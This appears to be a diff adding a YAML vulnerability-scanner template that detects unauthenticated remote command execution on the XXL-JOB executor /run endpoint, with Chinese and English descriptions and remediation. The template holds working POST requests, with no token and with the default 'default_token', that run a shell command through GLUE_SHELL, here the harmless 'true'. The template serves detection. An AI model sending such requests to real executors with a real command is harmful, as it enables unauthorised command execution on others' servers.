@@ -1,0 +1,82 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-xxljob-executor-unauth-run
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /run
+    Headers: 'Content-Type: application/json'
+    PostData: '{"jobId":1,"executorHandler":"demoJobHandler","executorParams":"demoJobHandler","executorBlockStrategy":"COVER_EARLY","executorTimeout":0,"logId":1,"logDateTime":1586629003729,"glueType":"GLUE_SHELL","glueSource":"true","glueUpdatetime":1586699003758,"broadcastIndex":0,"broadcastTotal":0}'
+    AdditionalParams: ''
+    Remark: 第 1 步不带 accessToken 调用执行器 /run（glueSource 为空操作 true）
+    ExecuteCondition: ''
+  - Method: POST
+    Url: /run
+    Headers: "Content-Type: application/json\nXXL-JOB-ACCESS-TOKEN: default_token"
+    PostData: '{"jobId":1,"executorHandler":"demoJobHandler","executorParams":"demoJobHandler","executorBlockStrategy":"COVER_EARLY","executorTimeout":0,"logId":2,"logDateTime":1586629003729,"glueType":"GLUE_SHELL","glueSource":"true","glueUpdatetime":1586699003758,"broadcastIndex":0,"broadcastTotal":0}'
+    AdditionalParams: ''
+    Remark: 第 2 步携带默认 accessToken=default_token 重试，覆盖 2.3.1+ 默认令牌场景
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      "code":200
+      "code" : 200
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-306
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [java]
+Tags: [rce, unauth]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: XXL-JOB 执行器 /run 未授权访问与默认 accessToken 身份绕过漏洞
+    Description: |
+      XXL-JOB 执行器（默认端口 9999）的 RESTful /run 接口在未配置
+      accessToken（2.3.1 之前默认无鉴权）或沿用 v2.3.1+ 默认值
+      default_token 时，可被直接调用并按 glueType（如 GLUE_SHELL）执行
+      glueSource 中的命令。
+      判定依据：本探测版依次以"无令牌"与"默认令牌 default_token"调用
+      /run，glueSource 为空操作命令 true（不产生任何副作用）；仅当响应
+      返回 code:200（任务被受理）才判定漏洞——令牌错误时返回
+      {"code":500,"msg":"The access token is wrong."}，接口不存在时为 404，
+      误报率低。已知边界：仅覆盖 2.2.0+ RESTful 执行器；2.2.0 之前的
+      Hessian 协议接口不在本模板范围内。
+    Solution: |
+      为执行器配置强随机 accessToken（勿使用 default_token 默认值）；
+      将执行器端口限制在内网，避免直接暴露公网；升级 XXL-JOB 至最新版本。
+  en:
+    Name: XXL-JOB Executor /run Unauthorized Access and Default accessToken Bypass
+    Description: |
+      The XXL-JOB executor RESTful /run endpoint (default port 9999) can be
+      invoked without authentication when accessToken is not configured
+      (pre-2.3.1) or left as the v2.3.1+ default value default_token, and
+      glueSource commands are executed per glueType (e.g. GLUE_SHELL).
+      Detection: this probe calls /run with no token and then with the
+      default token; glueSource is the no-op command "true" (no side
+      effects). The vulnerability is flagged only when the response is
+      code:200 (job accepted) - wrong tokens return code:500 and missing
+      endpoints return 404, low false positive.
+      Known limitation: covers RESTful executors (2.2.0+) only; the older
+      Hessian protocol is out of scope.
+    Solution: |
+      Configure a strong random accessToken for executors (never keep
+      default_token); restrict the executor port to internal networks;
+      upgrade XXL-JOB to the latest version.
